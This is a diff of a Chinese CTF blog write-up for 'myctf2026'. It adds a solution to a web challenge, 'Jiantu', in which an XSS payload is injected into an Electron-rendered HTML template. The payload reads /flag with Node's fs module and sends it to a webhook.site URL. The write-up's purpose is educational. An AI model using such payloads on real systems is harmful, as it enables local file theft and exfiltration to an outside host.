@@ -28,7 +28,7 @@
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://zomnap.top/img/myctf2026/week1/01.png">
 <meta property="article:published_time" content="2026-11-16T08:30:00.000Z">
-<meta property="article:modified_time" content="2026-11-16T08:45:32.624Z">
+<meta property="article:modified_time" content="2026-11-17T13:40:12.345Z">
 <meta property="article:author" content="Zomnap">
 <meta property="article:tag" content="CTF">
 <meta name="twitter:card" content="summary_large_image">
@@ -374,6 +374,27 @@
 
 <p>拿到flag</p>
 <p><img src="/img/myctf2026/week1/32.png" srcset="/img/loading.gif" lazyload></p>
+<h2 id="Jiantu"><a href="#Jiantu" class="headerlink" title="Jiantu"></a>Jiantu</h2><p>先随便注册一个账号（送100积分买会员的），查看会员中心</p>
+<p><img src="/img/myctf2026/week2/1.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现可以自定义html模板且上交的payload会放到云端渲染，可以猜测考点是xss或者xxe，更偏一点的可能会考js原型链污染之类的</p>
+<p>随便刷了点payload后发现</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">b</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">&#x27;webhook&#x27;</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">b</span>&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p>在网页上有回显</p>
+<p><img src="/img/myctf2026/week2/2.png" srcset="/img/loading.gif" lazyload></p>
+<p>靶机能出网，可以尝试利用模板渲染来执行readfile</p>
+<p>先信息收集</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">b</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">x</span> <span class="hljs-attr">onerror</span>=<span class="hljs-string">&quot;new Image().src=&#x27;https://webhook.site/2ec43ecf-0364-4e1f-98f3-c7b6236669b3/&#x27;+encodeURIComponent(typeof require)&quot;</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">b</span>&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p><img src="/img/myctf2026/week2/3.png" srcset="/img/loading.gif" lazyload></p>
+<p>发现技术栈用的是Electron，而这个模板渲染有个漏洞可以利用<a target="_blank" rel="noopener" href="https://www.cnblogs.com/xkxf/p/15526414.html">Electron读取本地文件并显示 - xkfx - 博客园</a></p>
+<figure class="highlight js"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><code class="hljs js"><span class="hljs-comment">// renderer.js</span><br><br><span class="hljs-keyword">let</span> fs = <span class="hljs-built_in">require</span>(<span class="hljs-string">&quot;fs&quot;</span>);<br><br>fs.<span class="hljs-title function_">readFile</span>(<span class="hljs-string">&#x27;local_file.txt&#x27;</span>, <span class="hljs-function">(<span class="hljs-params">err, data</span>) =&gt;</span> &#123;<br>    <span class="hljs-keyword">if</span> (err) <span class="hljs-keyword">return</span> <span class="hljs-variable language_">console</span>.<span class="hljs-title function_">error</span>(err);<br>    <span class="hljs-variable language_">console</span>.<span class="hljs-title function_">log</span>(data.<span class="hljs-title function_">toString</span>());<br>&#125;);<br></code></pre></td></tr></table></figure>
+
+<p>直接用nodejs的fs模块搭配上Electron的readFileSync读取文件</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">b</span>&gt;</span><span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">x</span> <span class="hljs-attr">onerror</span>=<span class="hljs-string">&quot;new Image().src=&#x27;https://webhook.site/2ec43ecf-0364-4e1f-98f3-c7b6236669b3/x?d=&#x27;+encodeURIComponent(require(&#x27;fs&#x27;).readFileSync(&#x27;/flag&#x27;))&quot;</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">b</span>&gt;</span><br></code></pre></td></tr></table></figure>
+
+<p><img src="/img/myctf2026/week2/4.png" srcset="/img/loading.gif" lazyload></p>
+<p>没有waf拦，直接读取&#x2F;flag</p>
 <h2 id="Misc"><a href="#Misc" class="headerlink" title="Misc"></a>Misc</h2><h3 id="hidden-height"><a href="#hidden-height" class="headerlink" title="hidden_height"></a>hidden_height</h3><p><strong>随波逐流一把梭</strong></p>
 <p><img src="/img/myctf2026/week1/33.png" srcset="/img/loading.gif" lazyload></p>
 <p><img src="/img/myctf2026/week1/34.png" srcset="/img/loading.gif" lazyload></p>
@@ -578,8 +599,8 @@
 
   <script src="/js/navbar-hide.js"></script>
   <script>window.BLOG_COUNTER = {"api":"https://abacus.jasoncameron.dev","namespace":"zomnap-blog","site_pv_offset":2259,"site_uv_offset":1146,"page_pv_offset":0,"page_offsets":{"/2026/03/10/vn-ctf2026/":1,"/2026/03/14/auth-china/":2,"/2026/03/19/放开我的变量/":5,"/2026/04/05/xss/":8,"/2026/04/07/xxe/":6,"/2026/04/08/upload/":5,"/2026/04/10/js/":3,"/2026/04/11/include/":1,"/2026/04/14/rce/":9,"/2026/04/28/linux/":1,"/2026/05/30/misc-web/":2,"/2026/05/31/yuwangbei/":2,"/2026/06/01/0xgame2025/":4,"/2026/06/07/浙江警察学院第九届信息网络安全竞赛/":10,"/2026/06/10/xtctf2026/":16,"/2026/07/06/summary/":55,"/2026/07/13/uploads/":16,"/2026/08/23/summer2026/":29,"/2026/09/15/taco-1/":16,"/2026/09/27/msctf2026/":1,"/2026/11/16/myctf2026/":1}};</script>
-  <script src="/js/visitor-counter.js?v=mwj7sbzi"></script>
-  <script src="/js/footer.js?v=mwj7sbzi"></script>
+  <script src="/js/visitor-counter.js?v=mxlozd89"></script>
+  <script src="/js/footer.js?v=mxlozd89"></script>
   <script src="/js/corner-cat.js"></script>
   <!-- hexo injector body_end end --></body>
 </html>
